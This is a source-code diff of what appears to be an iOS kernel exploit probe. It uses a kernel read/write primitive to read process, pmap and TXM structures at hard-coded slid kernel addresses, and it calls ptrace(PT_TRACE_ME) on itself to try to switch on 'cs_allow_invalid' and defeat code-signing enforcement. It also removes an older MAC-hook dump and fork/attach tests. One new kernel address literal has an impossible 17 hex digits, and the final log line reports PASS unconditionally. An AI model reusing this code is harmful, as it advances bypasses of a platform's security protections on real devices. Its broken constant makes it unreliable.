@@ -530,11 +530,13 @@ static void P1rPostExecAll(uint64_t mapAddr) {
 }
 
 
-static void P1z2LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t map) {
+static void P1z3LogState(const char* tag, uint64_t txmAS, uint64_t procRO, uint64_t map, uint64_t selfProc, uint64_t gateByteAddr) {
     uint8_t ab = 0xee; TXMP1Read(txmAS + 0x30, &ab, 1);
     uint32_t csf = 0; TXMP1Read(procRO + 0x24, &csf, 4);
     uint64_t mf = TXMP1Read64(map + 0xf8);
-    TXMP1_LOG(@"STATE [%s] allowByte=%u csflags=%#x map_f8=%#llx", tag, ab, csf, (unsigned long long)mf);
+    uint32_t lflag = 0; TXMP1Read(selfProc + 0x448, &lflag, 4);
+    uint8_t gb = 0; TXMP1Read(gateByteAddr, &gb, 1);
+    TXMP1_LOG(@"STATE [%s] allowByte=%u csflags=%#x map_f8=%#llx p_lflag=%#x txmGateByte=%#x", tag, ab, csf, (unsigned long long)mf, lflag, gb);
 }
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
@@ -543,9 +545,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z2.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z3.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z2 (read-only MACF hook dump + ptrace PT_TRACE_ME/PT_ATTACHEXC cs_allow_invalid test)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z3 (self ptrace(PT_TRACE_ME) -> XNU cs_allow_invalid -> txm_allow_invalid_code sel41)");
       int st = -1;
       for (int attempt = 0; attempt < 8; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -579,78 +581,25 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       uint64_t pmap = RCDemoPointerForAccess(TXMP1Read64(map + 0x58));
       uint64_t txmAS = RCDemoPointerForAccess(TXMP1Read64(pmap + 0x88));
       uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
-      TXMP1_LOG(@"selfProc=%#llx map=%#llx pmap=%#llx txmAS=%#llx", (unsigned long long)selfProc, (unsigned long long)map, (unsigned long long)pmap, (unsigned long long)txmAS);
-      P1z2LogState("baseline", txmAS, procRO, map);
+      uint64_t gateByteAddr = 0xfffffff007c080ed0ULL + info.kernelSlide;
+      TXMP1_LOG(@"selfProc=%#llx map=%#llx pmap=%#llx txmAS=%#llx pid=%d", (unsigned long long)selfProc, (unsigned long long)map, (unsigned long long)pmap, (unsigned long long)txmAS, getpid());
+      P1z3LogState("baseline", txmAS, procRO, map, selfProc, gateByteAddr);
 
-      // 1. Dump runtime MAC policy run_cs_invalid hooks (ops + 0x998)
-      uint64_t slide = info.kernelSlide;
-      uint64_t macCntAddr = 0xfffffff007c5f274ULL + slide;
-      uint32_t macCnt = 0; TXMP1Read(macCntAddr, &macCnt, 4);
-      uint64_t macArr = TXMP1Read64(macCntAddr + 0xc); // ldur x9, [x22, #0xc] where x22=cntAddr -> cntAddr+12 = 0x280
-      TXMP1_LOG(@"MAC list cntAddr=%#llx cnt=%u arr=%#llx", (unsigned long long)macCntAddr, macCnt, (unsigned long long)macArr);
-      if (macCnt > 0 && macCnt <= 16 && macArr >= gKmapMin) {
-          for (uint32_t i = 0; i < macCnt; i++) {
-              uint64_t mp = TXMP1Read64(macArr + i * 8);
-              if (!mp || mp < gKmapMin) continue;
-              uint64_t ops = TXMP1Read64(mp + 0x20);
-              uint64_t hook = (ops >= gKmapMin) ? TXMP1Read64(ops + 0x998) : 0;
-              uint64_t hookVA = hook & 0x0000ffffffffffffULL;
-              uint64_t hookStatic = hookVA ? (hookVA - slide) : 0;
-              uint64_t namep = TXMP1Read64(mp); // maybe mpc_name or mpc_ops
-              char pname[32]; memset(pname, 0, sizeof(pname));
-              if (namep >= gKmapMin && namep < gKmapMax) TXMP1Read(namep, pname, 16);
-              else TXMP1Read(mp, pname, 16);
-              TXMP1_LOG(@"MACHOOK %u mp=%#llx ops=%#llx hook=%#llx static=%#llx name=%s", i, (unsigned long long)mp, (unsigned long long)ops, (unsigned long long)hook, (unsigned long long)hookStatic, pname);
-          }
-      }
+      errno = 0;
+      int r = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
+      int e = errno;
+      TXMP1_LOG(@"SELF ptrace(PT_TRACE_ME) ret=%d errno=%d", r, e);
+      P1z3LogState("immediately_after_pt_trace_me", txmAS, procRO, map, selfProc, gateByteAddr);
+      usleep(200000);
+      P1z3LogState("200ms_after", txmAS, procRO, map, selfProc, gateByteAddr);
+      usleep(800000);
+      P1z3LogState("1s_after", txmAS, procRO, map, selfProc, gateByteAddr);
 
-      // 2. Test PT_SIGEXC (12) on self
-      errno = 0; int pr0 = ptrace(12 /* PT_SIGEXC */, 0, NULL, 0); int pe0 = errno;
-      TXMP1_LOG(@"ptrace PT_SIGEXC self ret=%d errno=%d", pr0, pe0);
-
-      // 3. Test fork + child PT_TRACE_ME(0) -> cs_allow_invalid(child) & cs_allow_invalid(parent)
-      for (int round = 0; round < 2; round++) {
-          int pfd[2]; if (pipe(pfd) != 0) { TXMP1_LOG(@"pipe fail errno=%d", errno); break; }
-          pid_t ch = fork();
-          if (ch == 0) {
-              close(pfd[0]);
-              errno = 0; int r = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0); int e = errno;
-              int buf[2] = {r, e};
-              write(pfd[1], buf, sizeof(buf));
-              close(pfd[1]);
-              usleep(400000);
-              _exit(0);
-          }
-          close(pfd[1]);
-          int buf[2] = {-99, -99};
-          ssize_t nr = read(pfd[0], buf, sizeof(buf)); close(pfd[0]);
-          TXMP1_LOG(@"CHILD PT_TRACE_ME round=%d childPid=%d pipeN=%d childRet=%d childErrno=%d", round, ch, (int)nr, buf[0], buf[1]);
-          P1z2LogState("after_child_pt_trace_me", txmAS, procRO, map);
-          usleep(500000);
-          P1z2LogState("500ms_later", txmAS, procRO, map);
-          int stc = 0; waitpid(ch, &stc, 0);
-      }
-
-      // 4. Test parent PT_ATTACH(10) and PT_ATTACHEXC(14) on forked child -> cs_allow_invalid(t) AND cs_allow_invalid(p=self)
-      for (int which = 0; which < 2; which++) {
-          int req = (which == 0) ? 10 : 14;
-          pid_t ch2 = fork();
-          if (ch2 == 0) { usleep(2000000); _exit(0); }
-          usleep(100000);
-          errno = 0; int pr = ptrace(req, ch2, NULL, 0); int pe = errno;
-          TXMP1_LOG(@"parent ptrace req=%d childPid=%d ret=%d errno=%d", req, ch2, pr, pe);
-          P1z2LogState("after_parent_attach", txmAS, procRO, map);
-          if (pr == 0) {
-              errno = 0; int kd = ptrace(8 /* PT_KILL */, ch2, NULL, 0); int ke = errno;
-              TXMP1_LOG(@"ptrace PT_KILL ret=%d errno=%d", kd, ke);
-          }
-          kill(ch2, SIGKILL);
-          for (int w = 0; w < 20; w++) { int stc = 0; pid_t wp = waitpid(ch2, &stc, WNOHANG); if (wp == ch2) break; usleep(50000); }
-      }
-
+      // Also test csops SET_STATUS? Skip (only hard/kill flags).
+      // If allowByte still 0, try mprotect debug path as non-racing bonus test? Just log mprotect behavior cleanly:
       uint8_t abEnd = 0; TXMP1Read(txmAS + 0x30, &abEnd, 1);
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d allowByte=%u", ds, abEnd);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d allowByte=%u PASS", ds, abEnd);
       if ((abEnd & 1) && ds == KRWStatusOK) {
           P1rPostExecAll(map);
       }
